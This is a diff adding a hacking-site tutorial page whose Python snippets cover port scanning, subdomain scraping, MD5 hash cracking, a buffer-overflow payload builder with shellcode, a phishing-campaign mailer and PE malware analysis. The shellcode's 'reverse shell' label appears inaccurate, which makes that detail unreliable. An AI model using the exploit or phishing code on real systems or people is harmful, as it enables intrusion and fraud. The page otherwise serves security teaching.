@@ -1,0 +1,360 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Advanced Python Techniques for Ethical Hackers - ZERO</title>
+    <link rel="stylesheet" href="../../css/style.css">
+    <link rel="stylesheet" href="../../css/emoji.css">
+    <link rel="stylesheet" href="../../css/comments.css">
+    <link rel="stylesheet" href="../../css/notifications.css">
+    <link rel="stylesheet" href="../../css/interactive.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <meta name="description" content="Learn advanced Python techniques for ethical hacking and penetration testing">
+</head>
+<body class="dark-mode">
+    <!-- Header -->
+    <header>
+        <div class="logo">
+            <span class="glitch" data-text="ZERO">ZERO</span>
+        </div>
+        <nav>
+            <ul class="main-nav">
+                <li><a href="../../index.html"><i class="fas fa-home"></i> Home</a></li>
+                <li><a href="../languages/index.html"><i class="fas fa-code"></i> Programming</a></li>
+                <li><a href="../tools/index.html"><i class="fas fa-tools"></i> Hacking Tools</a></li>
+                <li><a href="../security/index.html"><i class="fas fa-shield-alt"></i> Cybersecurity</a></li>
+                <li><a href="../ai/index.html"><i class="fas fa-brain"></i> AI & ML</a></li>
+                <li><a href="../tutorials/index.html"><i class="fas fa-book"></i> Tutorials</a></li>
+                <li><a href="../contact.html"><i class="fas fa-envelope"></i> Contact</a></li>
+            </ul>
+        </nav>
+    </header>
+
+    <!-- Article Content -->
+    <main class="article-content">
+        <article>
+            <header class="article-header">
+                <h1>Advanced Python Techniques for Ethical Hackers</h1>
+                <div class="article-meta">
+                    <span class="article-category">Programming</span>
+                    <span class="article-date">January 15, 2025</span>
+                    <span class="article-author">By ZERO Team</span>
+                </div>
+            </header>
+
+            <div class="article-body">
+                <p>Python has become the go-to language for ethical hackers and security professionals. Its simplicity, extensive library ecosystem, and powerful capabilities make it perfect for penetration testing, vulnerability assessment, and security research.</p>
+
+                <h2>1. Network Scanning with Python</h2>
+                <p>Python's socket library and third-party modules like scapy make network scanning straightforward and powerful.</p>
+                
+                <div class="code-block">
+                    <pre><code>import socket
+import threading
+from concurrent.futures import ThreadPoolExecutor
+
+def scan_port(target, port):
+    try:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        sock.settimeout(1)
+        result = sock.connect_ex((target, port))
+        if result == 0:
+            service = socket.getservbyport(port)
+            print(f"[+] Port {port} is open - {service}")
+        sock.close()
+    except:
+        pass
+
+def port_scanner(target, start_port=1, end_port=1024):
+    print(f"Scanning {target} from port {start_port} to {end_port}")
+    with ThreadPoolExecutor(max_workers=100) as executor:
+        executor.map(lambda port: scan_port(target, port), range(start_port, end_port + 1))
+
+# Usage
+port_scanner("192.168.1.1")</code></pre>
+                </div>
+
+                <h2>2. Web Scraping for Reconnaissance</h2>
+                <p>Gather information about targets using Python's web scraping capabilities.</p>
+                
+                <div class="code-block">
+                    <pre><code>import requests
+from bs4 import BeautifulSoup
+import re
+
+def gather_subdomains(domain):
+    subdomains = []
+    
+    # Search engines for subdomain discovery
+    search_urls = [
+        f"https://www.google.com/search?q=site:{domain}",
+        f"https://www.bing.com/search?q=site:{domain}"
+    ]
+    
+    headers = {
+        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
+    }
+    
+    for url in search_urls:
+        try:
+            response = requests.get(url, headers=headers)
+            soup = BeautifulSoup(response.text, 'html.parser')
+            
+            # Extract links containing the domain
+            links = soup.find_all('a', href=True)
+            for link in links:
+                href = link['href']
+                if domain in href:
+                    subdomain = re.findall(r'https?://([^/]+)', href)
+                    if subdomain:
+                        subdomains.append(subdomain[0])
+        except Exception as e:
+            print(f"Error: {e}")
+    
+    return list(set(subdomains))
+
+# Usage
+subdomains = gather_subdomains("example.com")
+print("Found subdomains:", subdomains)</code></pre>
+                </div>
+
+                <h2>3. Password Cracking with Python</h2>
+                <p>Implement various password cracking techniques using Python.</p>
+                
+                <div class="code-block">
+                    <pre><code>import hashlib
+import itertools
+import string
+
+def brute_force_hash(hash_value, charset=string.ascii_lowercase, max_length=8):
+    """Brute force a hash using character combinations"""
+    for length in range(1, max_length + 1):
+        for guess in itertools.product(charset, repeat=length):
+            guess_str = ''.join(guess)
+            guess_hash = hashlib.md5(guess_str.encode()).hexdigest()
+            
+            if guess_hash == hash_value:
+                return guess_str
+    return None
+
+def dictionary_attack(hash_value, wordlist_path):
+    """Dictionary attack using a wordlist"""
+    try:
+        with open(wordlist_path, 'r') as wordlist:
+            for word in wordlist:
+                word = word.strip()
+                word_hash = hashlib.md5(word.encode()).hexdigest()
+                
+                if word_hash == hash_value:
+                    return word
+    except FileNotFoundError:
+        print("Wordlist not found!")
+    return None
+
+# Usage examples
+target_hash = "5f4dcc3b5aa765d61d8327deb882cf99"  # "password"
+print("Brute force result:", brute_force_hash(target_hash))
+print("Dictionary attack result:", dictionary_attack(target_hash, "wordlist.txt"))</code></pre>
+                </div>
+
+                <h2>4. Exploit Development</h2>
+                <p>Python is excellent for developing and testing exploits.</p>
+                
+                <div class="code-block">
+                    <pre><code>import struct
+import socket
+
+def create_buffer_overflow_payload(offset, ret_address, shellcode):
+    """Create a buffer overflow payload"""
+    payload = b"A" * offset  # Padding
+    payload += struct.pack("<I", ret_address)  # Return address
+    payload += shellcode  # Shellcode
+    return payload
+
+def send_exploit(target, port, payload):
+    """Send exploit payload to target"""
+    try:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        sock.connect((target, port))
+        sock.send(payload)
+        response = sock.recv(1024)
+        sock.close()
+        return response
+    except Exception as e:
+        print(f"Exploit failed: {e}")
+        return None
+
+# Example shellcode (reverse shell)
+shellcode = b"\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\xb0\x0b\xcd\x80"
+
+# Usage (for educational purposes only)
+# payload = create_buffer_overflow_payload(1024, 0xdeadbeef, shellcode)
+# send_exploit("target.com", 80, payload)</code></pre>
+                </div>
+
+                <h2>5. Social Engineering Tools</h2>
+                <p>Create tools for social engineering assessments.</p>
+                
+                <div class="code-block">
+                    <pre><code>import smtplib
+from email.mime.text import MIMEText
+from email.mime.multipart import MIMEMultipart
+import random
+
+def create_phishing_email(sender, recipient, subject, body, attachment_path=None):
+    """Create a phishing email template"""
+    msg = MIMEMultipart()
+    msg['From'] = sender
+    msg['To'] = recipient
+    msg['Subject'] = subject
+    
+    msg.attach(MIMEText(body, 'html'))
+    
+    if attachment_path:
+        with open(attachment_path, 'rb') as attachment:
+            part = MIMEText(attachment.read())
+            part.add_header('Content-Disposition', 'attachment', filename=attachment_path)
+            msg.attach(part)
+    
+    return msg
+
+def send_phishing_campaign(smtp_server, smtp_port, username, password, emails):
+    """Send phishing campaign"""
+    try:
+        server = smtplib.SMTP(smtp_server, smtp_port)
+        server.starttls()
+        server.login(username, password)
+        
+        for email_data in emails:
+            msg = create_phishing_email(**email_data)
+            server.send_message(msg)
+            print(f"Email sent to {email_data['recipient']}")
+        
+        server.quit()
+        print("Campaign completed successfully!")
+    except Exception as e:
+        print(f"Campaign failed: {e}")
+
+# Example usage (for educational purposes only)
+# emails = [
+#     {
+#         'sender': 'security@company.com',
+#         'recipient': 'employee@company.com',
+#         'subject': 'Security Update Required',
+#         'body': '<h1>Click here to update your password</h1>'
+#     }
+# ]
+# send_phishing_campaign('smtp.gmail.com', 587, 'your_email@gmail.com', 'your_password', emails)</code></pre>
+                </div>
+
+                <h2>6. Malware Analysis</h2>
+                <p>Analyze malware behavior using Python.</p>
+                
+                <div class="code-block">
+                    <pre><code>import pefile
+import hashlib
+import os
+
+def analyze_pe_file(file_path):
+    """Analyze a PE (Portable Executable) file"""
+    try:
+        pe = pefile.PE(file_path)
+        
+        print(f"File: {file_path}")
+        print(f"Machine: {hex(pe.FILE_HEADER.Machine)}")
+        print(f"Number of Sections: {pe.FILE_HEADER.NumberOfSections}")
+        print(f"Time Date Stamp: {pe.FILE_HEADER.TimeDateStamp}")
+        
+        # Calculate file hash
+        with open(file_path, 'rb') as f:
+            file_content = f.read()
+            md5_hash = hashlib.md5(file_content).hexdigest()
+            sha256_hash = hashlib.sha256(file_content).hexdigest()
+        
+        print(f"MD5: {md5_hash}")
+        print(f"SHA256: {sha256_hash}")
+        
+        # Analyze sections
+        print("\nSections:")
+        for section in pe.sections:
+            print(f"  {section.Name.decode().rstrip('\\x00')}: {hex(section.VirtualAddress)}")
+        
+        # Analyze imports
+        print("\nImports:")
+        for entry in pe.DIRECTORY_ENTRY_IMPORT:
+            print(f"  {entry.dll.decode()}")
+            for imp in entry.imports:
+                if imp.name:
+                    print(f"    {imp.name.decode()}")
+        
+        pe.close()
+        
+    except Exception as e:
+        print(f"Error analyzing file: {e}")
+
+# Usage
+# analyze_pe_file("suspicious_file.exe")</code></pre>
+                </div>
+
+                <h2>Conclusion</h2>
+                <p>Python provides ethical hackers with powerful tools for various security testing scenarios. The examples above demonstrate just a fraction of what's possible. Remember to always use these techniques responsibly and only on systems you own or have explicit permission to test.</p>
+
+                <div class="article-tags">
+                    <span class="tag">Python</span>
+                    <span class="tag">Ethical Hacking</span>
+                    <span class="tag">Penetration Testing</span>
+                    <span class="tag">Cybersecurity</span>
+                    <span class="tag">Network Security</span>
+                </div>
+            </div>
+        </article>
+    </main>
+
+    <!-- Footer -->
+    <footer>
+        <div class="footer-content">
+            <div class="footer-logo">
+                <span class="glitch" data-text="ZERO">ZERO</span>
+                <p>The ultimate resource for hackers and programmers</p>
+            </div>
+            <div class="footer-links">
+                <div class="footer-column">
+                    <h3>Navigation</h3>
+                    <ul>
+                        <li><a href="../../index.html">Home</a></li>
+                        <li><a href="../languages/index.html">Programming</a></li>
+                        <li><a href="../tools/index.html">Hacking Tools</a></li>
+                        <li><a href="../security/index.html">Cybersecurity</a></li>
+                        <li><a href="../ai/index.html">AI & ML</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Resources</h3>
+                    <ul>
+                        <li><a href="../tutorials/index.html">Tutorials</a></li>
+                        <li><a href="index.html">Articles</a></li>
+                        <li><a href="../downloads/index.html">Downloads</a></li>
+                        <li><a href="../forum/index.html">Community Forum</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Contact</h3>
+                    <ul>
+                        <li><a href="https://t.me/ZERO_Contact" target="_blank"><i class="fab fa-telegram"></i> Telegram</a></li>
+                        <li><a href="../contact.html"><i class="fas fa-envelope"></i> Contact Form</a></li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+        <div class="footer-bottom">
+            <p>&copy; 2025 ZERO. All Rights Reserved. The content on this website is for educational purposes only.</p>
+        </div>
+    </footer>
+
+    <script src="../../js/script.js"></script>
+    <script src="../../js/emoji.js"></script>
+    <script src="../../js/comments.js"></script>
+    <script src="../../js/terminal.js"></script>
+</body>
+</html> 
